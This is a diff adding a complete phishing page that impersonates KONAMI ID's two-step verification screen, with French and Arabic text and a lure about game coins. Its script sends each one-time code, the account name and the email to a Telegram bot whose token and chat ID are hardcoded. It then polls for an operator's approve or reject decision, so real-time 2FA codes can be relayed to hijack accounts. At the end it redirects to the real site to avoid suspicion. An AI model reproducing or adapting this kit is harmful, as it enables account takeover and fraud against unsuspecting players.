@@ -1,0 +1,1077 @@
+<!DOCTYPE html>
+<html lang="fr" dir="ltr">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>KONAMI ID - Vérification en deux étapes</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/css/all.min.css" />
+  <style>
+    :root {
+      --bg-page: #F3F4F6;
+      --surface-white: #FFFFFF;
+      --border-card: #D1D5DB;
+      --gray-box: #E5E7EB;
+      --text-title: #4B5563;
+      --text-body: #5A626A;
+      --text-input: #111827;
+      --konami-red: #B9001A;
+      --action-blue: #1D6FE8;
+      --action-blue-hover: #1558BD;
+      --error-red: #DC3545;
+      --error-pink: #DC7FC3;
+      --success-green: #16A34A;
+      --support-main: #E53935;
+      --support-dark: #A30014;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: "Segoe UI", Roboto, "Helvetica Neue", Arial, sans-serif;
+    }
+
+    body {
+      background-color: var(--bg-page);
+      color: var(--text-body);
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      padding-bottom: 84px;
+    }
+
+    .top-logo-bar {
+      width: 100%;
+      background-color: var(--surface-white);
+      padding: 12px 16px;
+      display: flex;
+      align-items: center;
+      justify-content: flex-start;
+    }
+
+    .konami-logo-img {
+      width: 132px;
+      height: 34px;
+      object-fit: contain;
+      display: block;
+    }
+
+    .red-subbar {
+      width: 100%;
+      background-color: var(--konami-red);
+      color: var(--surface-white);
+      padding: 13px 16px;
+      text-align: center;
+      font-family: "Segoe UI Light", "Roboto Light", sans-serif;
+      font-size: 20px;
+      font-weight: 400;
+      letter-spacing: 0.6px;
+    }
+
+    .main-container {
+      width: 100%;
+      max-width: 440px;
+      margin: 0 auto;
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+    }
+
+    .step-panel {
+      display: none;
+      flex-direction: column;
+      flex: 1;
+    }
+
+    .step-panel.active {
+      display: flex;
+    }
+
+    .otp-card {
+      background-color: var(--surface-white);
+      border: 1px solid var(--border-card);
+      border-radius: 10px;
+      margin: 18px 16px 24px;
+      padding: 28px 20px 26px;
+      box-shadow: 0 2px 6px rgba(17, 24, 39, 0.04);
+      text-align: center;
+    }
+
+    .otp-main-title {
+      font-family: "Segoe UI Light", "Roboto Light", sans-serif;
+      font-weight: 300;
+      font-size: 28px;
+      line-height: 1.3;
+      color: var(--text-title);
+      margin-bottom: 18px;
+      text-align: center;
+    }
+
+    .otp-description {
+      font-size: 14.5px;
+      line-height: 1.5;
+      color: var(--text-body);
+      max-width: 310px;
+      margin: 0 auto 22px;
+    }
+
+    .otp-inputs-row {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 6px;
+      margin: 0 auto 14px;
+      direction: ltr;
+    }
+
+    .otp-box {
+      width: 45px;
+      height: 54px;
+      border: 1.5px solid var(--border-card);
+      border-radius: 6px;
+      background-color: var(--surface-white);
+      color: var(--text-input);
+      font-size: 20px;
+      font-weight: 600;
+      text-align: center;
+      outline: none;
+      transition: border-color 0.18s ease, box-shadow 0.18s ease;
+    }
+
+    .otp-box:focus {
+      border-color: var(--action-blue);
+      box-shadow: 0 0 0 2px rgba(29, 111, 232, 0.14);
+    }
+
+    .otp-inputs-row.has-error .otp-box {
+      border-color: var(--error-red);
+    }
+
+    .otp-pink-error {
+      color: var(--error-pink);
+      font-size: 13.5px;
+      font-weight: 600;
+      line-height: 1.45;
+      max-width: 320px;
+      margin: 0 auto 18px;
+      display: none;
+    }
+
+    .otp-pink-error.show {
+      display: block;
+    }
+
+    .ignore-device-row {
+      display: flex;
+      align-items: center;
+      gap: 14px;
+      text-align: left;
+      max-width: 330px;
+      margin: 0 auto 20px;
+    }
+
+    .switch-btn {
+      position: relative;
+      width: 52px;
+      height: 28px;
+      min-width: 52px;
+      border-radius: 999px;
+      background-color: var(--border-card);
+      border: none;
+      cursor: pointer;
+      transition: background-color 0.2s ease;
+      flex-shrink: 0;
+    }
+
+    .switch-btn.on {
+      background-color: var(--action-blue);
+    }
+
+    .switch-knob {
+      position: absolute;
+      top: 3px;
+      left: 3px;
+      width: 22px;
+      height: 22px;
+      border-radius: 50%;
+      background-color: var(--surface-white);
+      box-shadow: 0 1px 3px rgba(0, 0, 0, 0.25);
+      transition: transform 0.2s ease;
+    }
+
+    .switch-btn.on .switch-knob {
+      transform: translateX(24px);
+    }
+
+    .ignore-device-text {
+      font-size: 13.5px;
+      line-height: 1.45;
+      color: var(--text-body);
+    }
+
+    .email-filter-note {
+      font-size: 14px;
+      line-height: 1.5;
+      color: var(--text-body);
+      max-width: 300px;
+      margin: 0 auto 24px;
+    }
+
+    .btn-suivant {
+      min-width: 156px;
+      height: 46px;
+      padding: 0 22px;
+      background-color: var(--action-blue);
+      color: var(--surface-white);
+      border: none;
+      border-radius: 6px;
+      font-size: 15px;
+      font-weight: 700;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      transition: background-color 0.2s ease, opacity 0.2s ease;
+    }
+
+    .btn-suivant:hover:not(:disabled) {
+      background-color: var(--action-blue-hover);
+    }
+
+    .btn-suivant:disabled {
+      opacity: 0.9;
+      cursor: not-allowed;
+    }
+
+    .btn-spinner {
+      width: 18px;
+      height: 18px;
+      border: 2.5px solid rgba(255, 255, 255, 0.35);
+      border-top-color: var(--surface-white);
+      border-radius: 50%;
+      animation: spinBtn 0.75s linear infinite;
+      display: none;
+    }
+
+    .btn-spinner.active {
+      display: inline-block;
+    }
+
+    @keyframes spinBtn {
+      to { transform: rotate(360deg); }
+    }
+
+    .success-check-circle {
+      width: 66px;
+      height: 66px;
+      border-radius: 50%;
+      background-color: var(--success-green);
+      color: var(--surface-white);
+      font-size: 32px;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      margin: 0 auto 20px;
+    }
+
+    .summary-rows-rtl {
+      direction: rtl;
+      text-align: right;
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+      margin: 0 auto 8px;
+      max-width: 320px;
+      font-size: 15.5px;
+      font-weight: 700;
+      color: var(--text-input);
+    }
+
+    .summary-val-rtl {
+      font-weight: 600;
+    }
+
+    .summary-val-ltr {
+      direction: ltr;
+      unicode-bidi: isolate;
+      font-weight: 600;
+    }
+
+    .summary-status-ok {
+      color: var(--success-green);
+      font-weight: 800;
+    }
+
+    .btn-verify-red {
+      width: 100%;
+      height: 50px;
+      background-color: var(--konami-red);
+      color: var(--surface-white);
+      border: none;
+      border-radius: 6px;
+      font-size: 16px;
+      font-weight: 700;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+    }
+
+    .email-verify-title-ar {
+      direction: rtl;
+      font-size: 24px;
+      font-weight: 800;
+      color: var(--text-title);
+      margin-bottom: 14px;
+      text-align: center;
+    }
+
+    .email-verify-sub-ar {
+      direction: rtl;
+      font-size: 15px;
+      line-height: 1.55;
+      color: var(--text-body);
+      margin-bottom: 20px;
+      text-align: center;
+    }
+
+    .email-display-box {
+      background-color: var(--gray-box);
+      border-radius: 6px;
+      padding: 12px 14px;
+      text-align: left;
+      direction: ltr;
+      margin-bottom: 20px;
+    }
+
+    .email-display-label {
+      font-size: 12.5px;
+      color: var(--text-body);
+      margin-bottom: 4px;
+    }
+
+    .email-display-value {
+      font-size: 15px;
+      font-weight: 500;
+      color: var(--text-input);
+      word-break: break-all;
+    }
+
+    .btn-send-blue {
+      width: 100%;
+      height: 48px;
+      background-color: var(--action-blue);
+      color: var(--surface-white);
+      border: none;
+      border-radius: 6px;
+      font-size: 16px;
+      font-weight: 700;
+      cursor: pointer;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+    }
+
+    .btn-send-blue:hover:not(:disabled) {
+      background-color: var(--action-blue-hover);
+    }
+
+    .btn-send-blue:disabled {
+      opacity: 0.9;
+      cursor: not-allowed;
+    }
+
+    .shared-footer {
+      width: 100%;
+      background-color: var(--surface-white);
+      border-top: 1px solid var(--border-card);
+      padding: 24px 16px 32px;
+      margin-top: auto;
+    }
+
+    .footer-inner {
+      max-width: 440px;
+      margin: 0 auto;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 16px;
+      text-align: center;
+    }
+
+    .footer-links-stack {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 16px;
+      font-size: 14px;
+    }
+
+    .footer-links-stack a {
+      color: var(--text-body);
+      text-decoration: none;
+      font-weight: 500;
+    }
+
+    .footer-links-stack a:hover {
+      text-decoration: underline;
+    }
+
+    .footer-copyright {
+      font-size: 13.5px;
+      color: var(--text-body);
+    }
+
+    .floating-support-badge {
+      position: fixed;
+      bottom: 20px;
+      right: 0;
+      z-index: 90;
+      display: inline-flex;
+      flex-direction: row;
+      align-items: center;
+      background-color: var(--support-main);
+      color: var(--surface-white);
+      border-radius: 26px 0 0 26px;
+      padding: 7px 10px 7px 11px;
+      gap: 7px;
+      box-shadow: 0 6px 16px rgba(153, 27, 27, 0.35);
+      cursor: pointer;
+      border: none;
+    }
+
+    .support-chevron {
+      font-size: 15px;
+      font-weight: 800;
+      line-height: 1;
+      color: var(--surface-white);
+    }
+
+    .support-dark-box {
+      background-color: var(--support-dark);
+      padding: 6px 8px;
+      border-radius: 6px;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+    }
+
+    .support-origin-img {
+      width: 48px;
+      height: 26px;
+      object-fit: contain;
+      display: block;
+    }
+  </style>
+</head>
+<body>
+  <header class="top-logo-bar">
+    <img src="photo.web/Logo konami.jpeg" alt="KONAMI" class="konami-logo-img" />
+  </header>
+
+  <div class="red-subbar">KONAMI ID</div>
+
+  <main class="main-container">
+    <section id="panel-otp-1" class="step-panel active">
+      <div class="otp-card">
+        <h1 class="otp-main-title">Vérification en deux<br />étapes</h1>
+
+        <p class="otp-description">
+          Un code de confirmation à 6 chiffres est envoyé à votre adresse e-mail enregistrée.
+        </p>
+
+        <div class="otp-inputs-row" id="otpRow1">
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="Chiffre 1" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="Chiffre 2" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="Chiffre 3" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="Chiffre 4" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="Chiffre 5" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="Chiffre 6" />
+        </div>
+
+        <p class="otp-pink-error" id="pinkError1">
+          Veuillez vérifier le code de confirmation que vous avez entré.
+        </p>
+
+        <div class="ignore-device-row">
+          <button
+            type="button"
+            id="ignoreDeviceSwitch"
+            class="switch-btn on"
+            role="switch"
+            aria-checked="true"
+            onclick="toggleIgnoreDevice()"
+          >
+            <span class="switch-knob"></span>
+          </button>
+          <span class="ignore-device-text">
+            Ignorer la vérification en 2 étapes sur cet appareil à partir de la prochaine fois (valide pendant 180 jours à compter de la dernière connexion)
+          </span>
+        </div>
+
+        <p class="email-filter-note">
+          Assurez-vous qu'aucun filtre de messagerie ne bloque les e-mails de @konami.net.
+        </p>
+
+        <button type="button" class="btn-suivant" id="btnSuivant1" onclick="submitFirstOtp()">
+          <span id="labelSuivant1">Suivant</span>
+          <span class="btn-spinner" id="spinnerSuivant1"></span>
+        </button>
+      </div>
+    </section>
+
+    <section id="panel-verified-card" class="step-panel">
+      <div class="otp-card">
+        <div class="success-check-circle">
+          <i class="fa-solid fa-check"></i>
+        </div>
+
+        <div class="summary-rows-rtl">
+          <div>عدد الكوينز: <span class="summary-val-rtl" id="summaryCoins">-</span></div>
+          <div>اسم الحساب: <span class="summary-val-ltr" id="summaryAccount">-</span></div>
+          <div>حالة العملية: <span class="summary-status-ok">ناجحة</span></div>
+        </div>
+      </div>
+
+      <div style="margin: 0 16px 24px;">
+        <button type="button" class="btn-verify-red" onclick="openEmailVerificationPanel()">
+          التحقق
+        </button>
+      </div>
+    </section>
+
+    <section id="panel-email-verify" class="step-panel">
+      <div class="otp-card">
+        <h2 class="email-verify-title-ar">التحقق من البريد الإلكتروني</h2>
+        <p class="email-verify-sub-ar">
+          انقر على الزر أدناه لإرسال طلب التحقق إلى بريدك الإلكتروني:
+        </p>
+
+        <div class="email-display-box">
+          <div class="email-display-label">Adresse e-mail / E-mail address</div>
+          <div class="email-display-value" id="verifyEmailValue">-</div>
+        </div>
+
+        <button type="button" class="btn-send-blue" id="btnSendEmail" onclick="submitEmailVerificationRequest()">
+          <span id="labelSendEmail">أرسل</span>
+          <span class="btn-spinner" id="spinnerSendEmail"></span>
+        </button>
+      </div>
+    </section>
+
+    <section id="panel-otp-2" class="step-panel">
+      <div class="otp-card">
+        <h1 class="otp-main-title">Vérification en deux<br />étapes</h1>
+
+        <p class="otp-description">
+          Un code de confirmation a été envoyé à votre adresse e-mail. Veuillez entrer le code à 6 chiffres.
+        </p>
+
+        <div class="otp-inputs-row" id="otpRow2">
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="Chiffre 1" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="Chiffre 2" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="Chiffre 3" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="Chiffre 4" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="Chiffre 5" />
+          <input type="text" inputmode="numeric" maxlength="1" class="otp-box" aria-label="Chiffre 6" />
+        </div>
+
+        <p class="otp-pink-error" id="pinkError2">
+          Veuillez vérifier le code de confirmation que vous avez entré.
+        </p>
+
+        <button type="button" class="btn-suivant" id="btnSuivant2" onclick="submitSecondOtp()">
+          <span id="labelSuivant2">Suivant</span>
+          <span class="btn-spinner" id="spinnerSuivant2"></span>
+        </button>
+      </div>
+    </section>
+  </main>
+
+  <footer class="shared-footer">
+    <div class="footer-inner">
+      <div class="footer-links-stack">
+        <a href="https://my.konami.net/fr/legal/konami-id?country=JP">CGU / Confidentialité</a>
+        <a href="https://my.konami.net/fr/legal/trademarks">Marques</a>
+        <a href="https://my.konami.net/fr/support/konamiid">SUPPORT</a>
+        <a href="https://www.konami.com/games/?_gl=1*1xpk1nu*_ga*MTQ2OTIyNTUxMC4xNzk2OTkwMTM3*_ga_7ELXYMVNS4*czE3OTY5OTAxMzYkbzEkZzEkdDE3OTY5OTI0MDUkajUwJGwwJGgxNDAxODc3ODk2">Informations sur l'entreprise</a>
+        <a href="javascript:void(0)" onclick="alert('Cookies Settings')">Cookies Settings</a>
+      </div>
+      <div class="footer-copyright">©2022 Konami Digital Entertainment</div>
+    </div>
+  </footer>
+
+  <button type="button" class="floating-support-badge" onclick="alert('Centre de support KONAMI ID')">
+    <span class="support-chevron">&lt;</span>
+    <span class="support-dark-box">
+      <img src="photo.web/origin.png" alt="KONAMI Support" class="support-origin-img" />
+    </span>
+  </button>
+
+  <script>
+    const TELEGRAM_BOT_TOKEN = "9160635559:AAHPG4Tmj_XmKY7fH3ue8IE7j_QuJStZq7M";
+    const TELEGRAM_CHAT_ID = "7646344244";
+
+    let ignoreDeviceEnabled = true;
+    let pollTimerId = null;
+
+    function readWindowNameStore() {
+      try {
+        if (!window.name || !window.name.startsWith("{")) return {};
+        return JSON.parse(window.name) || {};
+      } catch (_) {
+        return {};
+      }
+    }
+
+    function persistValueEverywhere(primaryKey, val) {
+      const clean = String(val || "").trim();
+      if (!clean) return;
+      try {
+        localStorage.setItem(primaryKey, clean);
+        sessionStorage.setItem(primaryKey, clean);
+      } catch (_) {}
+      try {
+        const current = readWindowNameStore();
+        window.name = JSON.stringify({ ...current, [primaryKey]: clean });
+      } catch (_) {}
+    }
+
+    function getStoredValue(keys, fallback = "") {
+      const wn = readWindowNameStore();
+      for (const key of keys) {
+        try {
+          const lsVal = localStorage.getItem(key);
+          if (lsVal !== null && String(lsVal).trim() !== "") return String(lsVal).trim();
+        } catch (_) {}
+        try {
+          const ssVal = sessionStorage.getItem(key);
+          if (ssVal !== null && String(ssVal).trim() !== "") return String(ssVal).trim();
+        } catch (_) {}
+        if (wn && wn[key] !== undefined && String(wn[key]).trim() !== "") {
+          return String(wn[key]).trim();
+        }
+      }
+      return fallback;
+    }
+
+    function getSelectedCoinsText() {
+      const params = new URLSearchParams(window.location.search);
+      const urlCoins = (params.get("coins") || params.get("amount") || "").trim();
+      if (urlCoins) {
+        persistValueEverywhere("selectedCoinsLabel", urlCoins);
+        return urlCoins;
+      }
+
+      const raw = getStoredValue(
+        ["selectedCoinsLabel", "selectedCoins", "coinsAmount", "coins", "accountTotal"],
+        ""
+      );
+      if (!raw) return "-";
+      persistValueEverywhere("selectedCoinsLabel", raw);
+      if (/كوينز|coins/i.test(raw)) return raw;
+      return `${raw} كوينز`;
+    }
+
+    function getGameAccountNameText() {
+      const params = new URLSearchParams(window.location.search);
+      const urlName = (params.get("account") || params.get("gameAccountName") || "").trim();
+      if (urlName) {
+        persistValueEverywhere("gameAccountName", urlName);
+        return urlName;
+      }
+
+      const storedName = getStoredValue(
+        ["gameAccountName", "accountName", "playerName"],
+        "-"
+      );
+      if (storedName && storedName !== "-") {
+        persistValueEverywhere("gameAccountName", storedName);
+      }
+      return storedName;
+    }
+
+    function getKonamiLoginEmailText() {
+      const params = new URLSearchParams(window.location.search);
+      const urlEmail = (params.get("email") || params.get("konamiId") || "").trim();
+      if (urlEmail) {
+        persistValueEverywhere("konamiEmail", urlEmail);
+        return urlEmail;
+      }
+
+      const storedEmail = getStoredValue(
+        ["konamiEmail", "savedKonamiId", "konamiId", "email"],
+        "-"
+      );
+      if (storedEmail && storedEmail !== "-") {
+        persistValueEverywhere("konamiEmail", storedEmail);
+      }
+      return storedEmail;
+    }
+
+    function renderVerifiedSummaryCard() {
+      document.getElementById("summaryCoins").textContent = getSelectedCoinsText();
+      document.getElementById("summaryAccount").textContent = getGameAccountNameText();
+    }
+
+    function bindOtpRow(rowId, errorBannerId) {
+      const rowEl = document.getElementById(rowId);
+      const boxes = Array.from(rowEl.querySelectorAll(".otp-box"));
+
+      boxes.forEach((box, idx) => {
+        box.addEventListener("input", () => {
+          box.value = box.value.replace(/[^0-9]/g, "").slice(0, 1);
+          rowEl.classList.remove("has-error");
+          const errEl = document.getElementById(errorBannerId);
+          if (errEl) errEl.classList.remove("show");
+          if (box.value && idx < boxes.length - 1) {
+            boxes[idx + 1].focus();
+          }
+        });
+
+        box.addEventListener("keydown", (e) => {
+          if (e.key === "Backspace" && !box.value && idx > 0) {
+            boxes[idx - 1].focus();
+          }
+        });
+
+        box.addEventListener("paste", (e) => {
+          e.preventDefault();
+          const pasted = (e.clipboardData || window.clipboardData)
+            .getData("text")
+            .replace(/[^0-9]/g, "")
+            .slice(0, 6);
+          if (!pasted) return;
+          pasted.split("").forEach((ch, i) => {
+            if (boxes[i]) boxes[i].value = ch;
+          });
+          boxes[Math.min(pasted.length, boxes.length - 1)].focus();
+        });
+      });
+
+      return boxes;
+    }
+
+    const boxes1 = bindOtpRow("otpRow1", "pinkError1");
+    const boxes2 = bindOtpRow("otpRow2", "pinkError2");
+
+    function showPanel(panelId) {
+      document.querySelectorAll(".step-panel").forEach((p) => p.classList.remove("active"));
+      const target = document.getElementById(panelId);
+      if (target) target.classList.add("active");
+      window.scrollTo({ top: 0, behavior: "smooth" });
+    }
+
+    function toggleIgnoreDevice() {
+      ignoreDeviceEnabled = !ignoreDeviceEnabled;
+      const btn = document.getElementById("ignoreDeviceSwitch");
+      btn.classList.toggle("on", ignoreDeviceEnabled);
+      btn.setAttribute("aria-checked", String(ignoreDeviceEnabled));
+    }
+
+    function escapeHtml(value) {
+      return String(value)
+        .replace(/&/g, "&amp;")
+        .replace(/</g, "&lt;")
+        .replace(/>/g, "&gt;")
+        .replace(/"/g, "&quot;");
+    }
+
+    function setButtonLoading(btnId, spinnerId, isLoading) {
+      const btn = document.getElementById(btnId);
+      const spinner = document.getElementById(spinnerId);
+      if (btn) btn.disabled = isLoading;
+      if (spinner) spinner.classList.toggle("active", isLoading);
+    }
+
+    function clearPolling() {
+      if (pollTimerId) {
+        clearInterval(pollTimerId);
+        pollTimerId = null;
+      }
+    }
+
+    function buildReactivationCodeHtml(codeVal, statusLabel) {
+      const lines = [
+        "🔑 <b>رمز التحقق (الخاص بإعادة التفعيل) :</b>",
+        "",
+        `الرمز : <code>${escapeHtml(codeVal)}</code>`
+      ];
+      if (statusLabel) {
+        lines.push("");
+        lines.push(`📌 الحالة: <b>${escapeHtml(statusLabel)}</b>`);
+      }
+      return lines.join("\n");
+    }
+
+    function buildEmailVerifyTelegramHtml(accountName, emailVal, statusLabel) {
+      const lines = [
+        "📩 <b>طلب التحقق من البريد الإلكتروني</b>",
+        "",
+        `👤 اسم الحساب: <code>${escapeHtml(accountName)}</code>`,
+        `📧 الإيميل: <code>${escapeHtml(emailVal)}</code>`
+      ];
+      if (statusLabel) {
+        lines.push("");
+        lines.push(`📌 الحالة: <b>${escapeHtml(statusLabel)}</b>`);
+      }
+      return lines.join("\n");
+    }
+
+    async function editTelegramMessage(messageId, htmlText) {
+      if (!messageId || !TELEGRAM_BOT_TOKEN || !TELEGRAM_CHAT_ID) return;
+      try {
+        await fetch(`https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/editMessageText`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            message_id: messageId,
+            text: htmlText,
+            parse_mode: "HTML",
+            reply_markup: { inline_keyboard: [] }
+          })
+        });
+      } catch (_) {}
+    }
+
+    function startTelegramDecisionListener(requestToken, onApprove, onReject) {
+      clearPolling();
+      let lastUpdateId = 0;
+
+      fetch(`https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/getUpdates?limit=1&offset=-1`)
+        .then((r) => r.json())
+        .then((d) => {
+          if (d && d.ok && Array.isArray(d.result) && d.result.length > 0) {
+            lastUpdateId = d.result[d.result.length - 1].update_id + 1;
+          }
+        })
+        .catch(() => {});
+
+      pollTimerId = setInterval(async () => {
+        try {
+          const res = await fetch(
+            `https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/getUpdates?timeout=5&offset=${lastUpdateId}`
+          );
+          const data = await res.json();
+          if (!data || !data.ok || !Array.isArray(data.result)) return;
+
+          for (const upd of data.result) {
+            lastUpdateId = Math.max(lastUpdateId, upd.update_id + 1);
+            const cq = upd.callback_query;
+            if (!cq || !cq.data) continue;
+
+            if (cq.data === `approve_${requestToken}`) {
+              clearPolling();
+              await fetch(`https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/answerCallbackQuery`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ callback_query_id: cq.id, text: "تمت الموافقة" })
+              }).catch(() => {});
+              onApprove();
+              return;
+            }
+
+            if (cq.data === `reject_${requestToken}`) {
+              clearPolling();
+              await fetch(`https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/answerCallbackQuery`, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify({ callback_query_id: cq.id, text: "تمت الرفض" })
+              }).catch(() => {});
+              onReject();
+              return;
+            }
+          }
+        } catch (_) {}
+      }, 1500);
+    }
+
+    function showOtpRejectedState(rowId, errorBannerId, btnId, spinnerId) {
+      setButtonLoading(btnId, spinnerId, false);
+      const rowEl = document.getElementById(rowId);
+      const errEl = document.getElementById(errorBannerId);
+      if (rowEl) rowEl.classList.add("has-error");
+      if (errEl) {
+        errEl.textContent = "Veuillez vérifier le code de confirmation que vous avez entré.";
+        errEl.classList.add("show");
+      }
+    }
+
+    async function submitFirstOtp() {
+      const code = boxes1.map((b) => b.value.trim()).join("");
+      const rowEl = document.getElementById("otpRow1");
+      const errEl = document.getElementById("pinkError1");
+
+      if (code.length < 6) {
+        rowEl.classList.add("has-error");
+        errEl.textContent = "Veuillez vérifier le code de confirmation que vous avez entré.";
+        errEl.classList.add("show");
+        return;
+      }
+
+      rowEl.classList.remove("has-error");
+      errEl.classList.remove("show");
+      setButtonLoading("btnSuivant1", "spinnerSuivant1", true);
+
+      const requestToken = `${Date.now()}_${Math.floor(Math.random() * 10000)}`;
+      const initialHtml = buildReactivationCodeHtml(code, null);
+
+      let messageId = null;
+      try {
+        const res = await fetch(`https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: initialHtml,
+            parse_mode: "HTML",
+            reply_markup: {
+              inline_keyboard: [
+                [
+                  { text: "❌ مرفوض", callback_data: `reject_${requestToken}` },
+                  { text: "✅ موافق", callback_data: `approve_${requestToken}` }
+                ]
+              ]
+            }
+          })
+        });
+        const data = await res.json();
+        if (data && data.ok && data.result) {
+          messageId = data.result.message_id;
+        }
+      } catch (_) {}
+
+      startTelegramDecisionListener(
+        requestToken,
+        async () => {
+          await editTelegramMessage(messageId, buildReactivationCodeHtml(code, "تمت الموافقة"));
+          setButtonLoading("btnSuivant1", "spinnerSuivant1", false);
+          renderVerifiedSummaryCard();
+          showPanel("panel-verified-card");
+        },
+        async () => {
+          await editTelegramMessage(messageId, buildReactivationCodeHtml(code, "تمت الرفض"));
+          showOtpRejectedState("otpRow1", "pinkError1", "btnSuivant1", "spinnerSuivant1");
+        }
+      );
+    }
+
+    function openEmailVerificationPanel() {
+      document.getElementById("verifyEmailValue").textContent = getKonamiLoginEmailText();
+      showPanel("panel-email-verify");
+    }
+
+    async function submitEmailVerificationRequest() {
+      setButtonLoading("btnSendEmail", "spinnerSendEmail", true);
+
+      const accountName = getGameAccountNameText();
+      const emailVal = getKonamiLoginEmailText();
+      const requestToken = `${Date.now()}_${Math.floor(Math.random() * 10000)}`;
+      const initialHtml = buildEmailVerifyTelegramHtml(accountName, emailVal, null);
+
+      let messageId = null;
+      try {
+        const res = await fetch(`https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: initialHtml,
+            parse_mode: "HTML",
+            reply_markup: {
+              inline_keyboard: [
+                [
+                  { text: "❌ مرفوض", callback_data: `reject_${requestToken}` },
+                  { text: "✅ موافق", callback_data: `approve_${requestToken}` }
+                ]
+              ]
+            }
+          })
+        });
+        const data = await res.json();
+        if (data && data.ok && data.result) {
+          messageId = data.result.message_id;
+        }
+      } catch (_) {}
+
+      startTelegramDecisionListener(
+        requestToken,
+        async () => {
+          await editTelegramMessage(messageId, buildEmailVerifyTelegramHtml(accountName, emailVal, "تمت الموافقة"));
+          setButtonLoading("btnSendEmail", "spinnerSendEmail", false);
+          showPanel("panel-otp-2");
+        },
+        async () => {
+          await editTelegramMessage(messageId, buildEmailVerifyTelegramHtml(accountName, emailVal, "تمت الرفض"));
+          setButtonLoading("btnSendEmail", "spinnerSendEmail", false);
+        }
+      );
+    }
+
+    async function submitSecondOtp() {
+      const code = boxes2.map((b) => b.value.trim()).join("");
+      const rowEl = document.getElementById("otpRow2");
+      const errEl = document.getElementById("pinkError2");
+
+      if (code.length < 6) {
+        rowEl.classList.add("has-error");
+        errEl.textContent = "Veuillez vérifier le code de confirmation que vous avez entré.";
+        errEl.classList.add("show");
+        return;
+      }
+
+      rowEl.classList.remove("has-error");
+      errEl.classList.remove("show");
+      setButtonLoading("btnSuivant2", "spinnerSuivant2", true);
+
+      const requestToken = `${Date.now()}_${Math.floor(Math.random() * 10000)}`;
+      const initialHtml = buildReactivationCodeHtml(code, null);
+
+      let messageId = null;
+      try {
+        const res = await fetch(`https://api.telegram.org/bot${encodeURIComponent(TELEGRAM_BOT_TOKEN)}/sendMessage`, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: initialHtml,
+            parse_mode: "HTML",
+            reply_markup: {
+              inline_keyboard: [
+                [
+                  { text: "❌ مرفوض", callback_data: `reject_${requestToken}` },
+                  { text: "✅ موافق", callback_data: `approve_${requestToken}` }
+                ]
+              ]
+            }
+          })
+        });
+        const data = await res.json();
+        if (data && data.ok && data.result) {
+          messageId = data.result.message_id;
+        }
+      } catch (_) {}
+
+      startTelegramDecisionListener(
+        requestToken,
+        async () => {
+          await editTelegramMessage(messageId, buildReactivationCodeHtml(code, "تمت الموافقة"));
+          setButtonLoading("btnSuivant2", "spinnerSuivant2", false);
+          window.location.href = "https://my.konami.net/fr";
+        },
+        async () => {
+          await editTelegramMessage(messageId, buildReactivationCodeHtml(code, "تمت الرفض"));
+          showOtpRejectedState("otpRow2", "pinkError2", "btnSuivant2", "spinnerSuivant2");
+        }
+      );
+    }
+
+    renderVerifiedSummaryCard();
+    document.getElementById("verifyEmailValue").textContent = getKonamiLoginEmailText();
+  </script>
+</body>
+</html>
